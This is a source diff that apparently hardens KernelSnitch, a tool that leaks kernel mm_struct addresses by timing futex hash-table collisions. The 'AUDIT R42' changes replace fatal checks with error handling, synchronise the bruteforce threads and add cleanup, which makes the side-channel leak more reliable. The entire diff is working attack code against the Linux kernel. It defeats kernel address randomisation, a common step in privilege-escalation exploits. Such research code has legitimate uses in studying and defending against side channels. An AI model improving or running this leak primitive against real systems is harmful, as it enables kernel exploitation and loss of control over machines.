@@ -62,10 +62,12 @@ enum kernelsnitch_state {
     KERNELSNITCH_MM_NOT_FOUND,
     KERNELSNITCH_LAST,
 };
+/* AUDIT R42: 6 entries matching enum kernelsnitch_state order. */
 char *kernelsnitch_strings[KERNELSNITCH_LAST] = {
     "not initialized",
     "initialized",
     "collisions found",
+    "collisions not found",
     "mm_struct found",
     "mm_struct not found",
 };
@@ -95,6 +97,9 @@ struct kernelsnitch_shared_state {
     enum kernelsnitch_state state;
 
     int mte_enabled;
+
+    /* AUDIT R42: count of __do_increase threads that reached FUTEX_WAIT. */
+    volatile size_t inc_ready;
 };
 
 #define WAIT() do { for (size_t i = 0; i < 2; ++i) sched_yield(); } while (0)
@@ -121,9 +126,16 @@ static void *__do_increase(void *arg)
     struct inc_arg *inc_arg = (struct inc_arg *)arg;
     struct kernelsnitch_shared_state *ks = inc_arg->ks;
     size_t id = inc_arg->id;
-    SYSCHK(__futex((unsigned int *)&ks->inc_futex[id], FUTEX_WAIT_PRIVATE, 0, NULL, NULL, 0));
+    /* AUDIT R42: never SYSCHK/exit in a helper thread; signal that we are
+     * about to block in the futex before issuing FUTEX_WAIT. */
+    __atomic_add_fetch(&ks->inc_ready, 1, __ATOMIC_RELEASE);
+    if (__futex((unsigned int *)&ks->inc_futex[id], FUTEX_WAIT_PRIVATE, 0, NULL, NULL, 0) != 0) {
+        /* FUTEX_WAIT failure (incl. EINTR) -> clean exit of this thread only. */
+        free(inc_arg);
+        return NULL;
+    }
     free(inc_arg);
-    return 0;
+    return NULL;
 }
 
 /**
@@ -135,13 +147,40 @@ static void *__do_increase(void *arg)
 static void __increase(struct kernelsnitch_shared_state *ks, size_t id, size_t amount)
 {
     pthread_t tid;
+    size_t created = 0;
+    __atomic_store_n(&ks->inc_ready, 0, __ATOMIC_RELEASE);
     for (size_t i = 0; i < amount; ++i) {
+        /* AUDIT R42: explicit calloc / pthread_create checks (pthread_create
+         * returns positive errno on failure, never -1). */
         struct inc_arg *inc_arg = calloc(1, sizeof(struct inc_arg));
+        if (!inc_arg) {
+            pr_warning("__increase: calloc failed (%zu/%zu)\n", i, amount);
+            break;
+        }
         inc_arg->id = id;
         inc_arg->ks = ks;
-        SYSCHK(pthread_create(&tid, 0, __do_increase, (void *)inc_arg));
+        int rc = pthread_create(&tid, 0, __do_increase, (void *)inc_arg);
+        if (rc != 0) {
+            pr_warning("__increase: pthread_create failed rc=%d (%zu/%zu)\n", rc, i, amount);
+            free(inc_arg);
+            break;
+        }
+        created++;
     }
-    WAIT();
+    /* AUDIT R42: wait for all successfully created threads to reach the futex
+     * (replaces 2x sched_yield()), bounded by a 200 ms timeout. */
+    struct timespec start, now;
+    clock_gettime(CLOCK_MONOTONIC, &start);
+    for (;;) {
+        if (__atomic_load_n(&ks->inc_ready, __ATOMIC_ACQUIRE) >= created)
+            break;
+        clock_gettime(CLOCK_MONOTONIC, &now);
+        long long elapsed_ms = (now.tv_sec - start.tv_sec) * 1000LL +
+                               (now.tv_nsec - start.tv_nsec) / 1000000LL;
+        if (elapsed_ms >= 200)
+            break;
+        sched_yield();
+    }
 }
 
 /**
@@ -151,7 +190,10 @@ static void __increase(struct kernelsnitch_shared_state *ks, size_t id, size_t a
 #define AVERAGE (1<<3)
 static int __compare(const void *a, const void *b)
 {
-    return (*(size_t *)a - *(size_t *)b);
+    /* AUDIT R42: overflow-safe comparator. */
+    size_t x = *(const size_t *)a;
+    size_t y = *(const size_t *)b;
+    return (x > y) - (x < y);
 }
 
 /**
@@ -169,7 +211,9 @@ static size_t __measure(size_t futex_addr)
     for (size_t l = 0; l < REPEAT_MEASUREMENT; ++l) {
         sched_yield();
         t0 = rdtsc_begin();
-        SYSCHK(__futex((unsigned int *)futex_addr, FUTEX_WAKE_PRIVATE, 0, NULL, NULL, 0));
+        /* AUDIT R42: non-fatal futex wake — failure (e.g. EAGAIN) must not exit. */
+        int fret = __futex((unsigned int *)futex_addr, FUTEX_WAKE_PRIVATE, 0, NULL, NULL, 0);
+        (void)fret;
         t1 = rdtsc_end();
         __times[l] = t1 - t0;
     }
@@ -257,8 +301,14 @@ static void *__mm_leak(void *arg)
  */
 struct kernelsnitch_shared_state *kernelsnitch_setup(size_t __mm_struct_sz, size_t __mm_slab_order, size_t __thread_cnt, size_t __collision_cnt, size_t __verbose, size_t __mte_enabled)
 {
-    struct kernelsnitch_shared_state *ks = SYSCHK(mmap(0, sizeof(struct kernelsnitch_shared_state), PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0));
+    /* AUDIT R42: SYSCHK no longer exits; mmap failures must be handled here. */
+    struct kernelsnitch_shared_state *ks = mmap(0, sizeof(struct kernelsnitch_shared_state), PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0);
+    if (ks == MAP_FAILED || !ks) {
+        pr_warning("kernelsnitch_setup: mmap(ks) failed errno=%d\n", errno);
+        return NULL;
+    }
     ks->mm_struct = -1;
+    ks->inc_ready = 0;
     ks->mm_struct_sz = __mm_struct_sz;
     ks->mm_slab_order = __mm_slab_order;
     ks->cpu_cnt = sysconf(_SC_NPROCESSORS_ONLN)*2;
@@ -270,14 +320,20 @@ struct kernelsnitch_shared_state *kernelsnitch_setup(size_t __mm_struct_sz, size
     // unfortunately I have to use a the kernelsnitch_shared_state and mmap(shared) as find collisions and bruteforce might be in different processes!!!
     ks->futex_hash_table_size = 256*ks->cpu_cnt;
     ks->total_futexes = ks->futex_hash_table_size*ks->collisions*MULITPLE;
-    ks->times = (volatile size_t *)SYSCHK(mmap(0, sizeof(size_t)*ks->total_futexes, PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0));
-    ks->tids = (pthread_t *)SYSCHK(mmap(0, sizeof(pthread_t)*ks->thread_cnt, PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0));
-    ks->futexes = SYSCHK(mmap(0, FUTEX_SZ, PROT_NONE, MAP_ANON|MAP_PRIVATE|MAP_NORESERVE, -1, 0));
-    for (size_t addr = 0; addr < FUTEX_SZ; addr += FUTEX_MMAP_SZ)
-        SYSCHK(mmap((void *)((size_t)ks->futexes + addr), FUTEX_MMAP_SZ, PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED|MAP_FIXED, -1, 0));
+    ks->times = (volatile size_t *)mmap(0, sizeof(size_t)*ks->total_futexes, PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0);
+    if (ks->times == MAP_FAILED) { ks->times = NULL; goto ks_setup_fail; }
+    ks->tids = (pthread_t *)mmap(0, sizeof(pthread_t)*ks->thread_cnt, PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0);
+    if (ks->tids == MAP_FAILED) { ks->tids = NULL; goto ks_setup_fail; }
+    ks->futexes = (volatile unsigned char *)mmap(0, FUTEX_SZ, PROT_NONE, MAP_ANON|MAP_PRIVATE|MAP_NORESERVE, -1, 0);
+    if (ks->futexes == MAP_FAILED) { ks->futexes = NULL; goto ks_setup_fail; }
+    for (size_t addr = 0; addr < FUTEX_SZ; addr += FUTEX_MMAP_SZ) {
+        void *fr = mmap((void *)((size_t)ks->futexes + addr), FUTEX_MMAP_SZ, PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED|MAP_FIXED, -1, 0);
+        if (fr == MAP_FAILED) goto ks_setup_fail;
+    }
     ks->identity_diff = ((IDENTITY_END - IDENTITY_START)/ks->thread_cnt);
 
-    ks->futex_addrs = (volatile size_t *)SYSCHK(mmap(0, sizeof(size_t)*(ks->collisions + 1), PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0));
+    ks->futex_addrs = (volatile size_t *)mmap(0, sizeof(size_t)*(ks->collisions + 1), PROT_WRITE|PROT_READ, MAP_ANON|MAP_SHARED, -1, 0);
+    if (ks->futex_addrs == MAP_FAILED) { ks->futex_addrs = NULL; goto ks_setup_fail; }
 
     if (ks->verbose) pr_info("parameters cpu (%zd) mm_struct sz (%zx) mm slab order (%zd) thread cnt (%zd) collisions (%zd) mte %s\n",
         ks->cpu_cnt,
@@ -291,6 +347,15 @@ struct kernelsnitch_shared_state *kernelsnitch_setup(size_t __mm_struct_sz, size
 
     ks->state = KERNELSNITCH_INIT;
     return ks;
+
+ks_setup_fail:
+    pr_warning("kernelsnitch_setup: internal mmap failed errno=%d\n", errno);
+    if (ks->times) munmap((void *)ks->times, sizeof(size_t)*ks->total_futexes);
+    if (ks->tids) munmap((void *)ks->tids, sizeof(pthread_t)*ks->thread_cnt);
+    if (ks->futexes) munmap((void *)ks->futexes, FUTEX_SZ);
+    if (ks->futex_addrs) munmap((void *)ks->futex_addrs, sizeof(size_t)*(ks->collisions + 1));
+    munmap(ks, sizeof(struct kernelsnitch_shared_state));
+    return NULL;
 }
 
 /**
@@ -357,8 +422,17 @@ void kernelsnitch_bruteforce(struct kernelsnitch_shared_state *ks)
     if (ks->verbose) pr_info("start bruteforcing\n");
     reset_cpu_pin();
 
+    size_t created = 0;
+    int create_failed = 0;
     for (size_t i = 0; i < ks->thread_cnt; ++i) {
-        struct mm_leak_arg *mm_leak_arg = (struct mm_leak_arg *)SYSCHK(calloc(1, sizeof(struct mm_leak_arg)));
+        /* AUDIT R42: explicit NULL / rc != 0 checks; only join threads that
+         * were actually created, and mark failure as mm_struct = -1. */
+        struct mm_leak_arg *mm_leak_arg = (struct mm_leak_arg *)calloc(1, sizeof(struct mm_leak_arg));
+        if (!mm_leak_arg) {
+            pr_warning("kernelsnitch_bruteforce: calloc failed (%zu/%zu)\n", i, ks->thread_cnt);
+            create_failed = 1;
+            break;
+        }
         mm_leak_arg->ks = ks;
         mm_leak_arg->range.id = i;
         mm_leak_arg->range.start = IDENTITY_START + ks->identity_diff*i;
@@ -367,10 +441,21 @@ void kernelsnitch_bruteforce(struct kernelsnitch_shared_state *ks)
             mm_leak_arg->range.start = (mm_leak_arg->range.start & ~(COARSE_SZ - 1));
         if ((mm_leak_arg->range.end % COARSE_SZ )!= 0)
             mm_leak_arg->range.end = ((mm_leak_arg->range.end & ~(COARSE_SZ - 1)) + COARSE_SZ);
-        SYSCHK(pthread_create(&ks->tids[i], 0, __mm_leak, mm_leak_arg));
+        int rc = pthread_create(&ks->tids[i], 0, __mm_leak, mm_leak_arg);
+        if (rc != 0) {
+            pr_warning("kernelsnitch_bruteforce: pthread_create failed rc=%d (%zu/%zu)\n", rc, i, ks->thread_cnt);
+            free(mm_leak_arg);
+            create_failed = 1;
+            break;
+        }
+        created++;
     }
-    for (size_t i = 0; i < ks->thread_cnt; ++i)
+    for (size_t i = 0; i < created; ++i)
         pthread_join(ks->tids[i], 0);
+    if (create_failed) {
+        ks->mm_struct = (size_t)-1;
+        ks->found = 0;
+    }
     ks->state = (ks->mm_struct == (size_t)-1) ? KERNELSNITCH_MM_NOT_FOUND : KERNELSNITCH_MM_FOUND;
 }
 
@@ -381,14 +466,22 @@ void kernelsnitch_bruteforce(struct kernelsnitch_shared_state *ks)
  */
 size_t kernelsnitch_cleanup(struct kernelsnitch_shared_state *ks)
 {
-    ASSERT_pr((ks->state == KERNELSNITCH_MM_FOUND || ks->state == KERNELSNITCH_MM_NOT_FOUND), "wrong state\n");
-    munmap((void *)ks->times, sizeof(size_t)*ks->total_futexes);
+    /* AUDIT R42: allow cleanup from any state (COLLISIONS_NOT_FOUND, etc.),
+     * only assert ks non-NULL. */
+    ASSERT_pr((ks != NULL), "ks must not be NULL\n");
+    if (!ks)
+        return (size_t)-1;
+    if (ks->times)
+        munmap((void *)ks->times, sizeof(size_t)*ks->total_futexes);
     ks->times = 0;
-    munmap((void *)ks->tids, sizeof(pthread_t)*ks->thread_cnt);
+    if (ks->tids)
+        munmap((void *)ks->tids, sizeof(pthread_t)*ks->thread_cnt);
     ks->tids = 0;
-    munmap((void *)ks->futex_addrs, sizeof(size_t)*(ks->collisions + 1));
+    if (ks->futex_addrs)
+        munmap((void *)ks->futex_addrs, sizeof(size_t)*(ks->collisions + 1));
     ks->futex_addrs = 0;
-    munmap((void *)ks->futexes, FUTEX_SZ);
+    if (ks->futexes)
+        munmap((void *)ks->futexes, FUTEX_SZ);
     ks->futexes = 0;
     size_t ret = ks->mm_struct;
     if (ks->verbose) pr_info("done\n");
@@ -409,6 +502,7 @@ size_t kernelsnitch_cleanup(struct kernelsnitch_shared_state *ks)
 size_t kernelsnitch_param(size_t __mm_struct_sz, size_t __mm_slab_order, size_t __thread_cnt, size_t __collision_cnt, size_t __verbose, size_t __mte_enabled)
 {
     struct kernelsnitch_shared_state *ks = kernelsnitch_setup(__mm_struct_sz, __mm_slab_order, __thread_cnt, __collision_cnt, __verbose, __mte_enabled);
+    if (!ks) return (size_t)-1; /* AUDIT R42 */
     if (ks->verbose) pr_info("===============================================\n");
     kernelsnitch_find_collisions(ks);
     if (ks->verbose) pr_info("===============================================\n");
@@ -423,6 +517,7 @@ size_t kernelsnitch_param(size_t __mm_struct_sz, size_t __mm_slab_order, size_t 
  */
 void kernelsnitch_print_state(struct kernelsnitch_shared_state *ks)
 {
+    if (!ks || ks->state < 0 || ks->state >= KERNELSNITCH_LAST) return; /* AUDIT R42 */
     pr_info("ks state: %s\n", kernelsnitch_strings[ks->state]);
 }
 
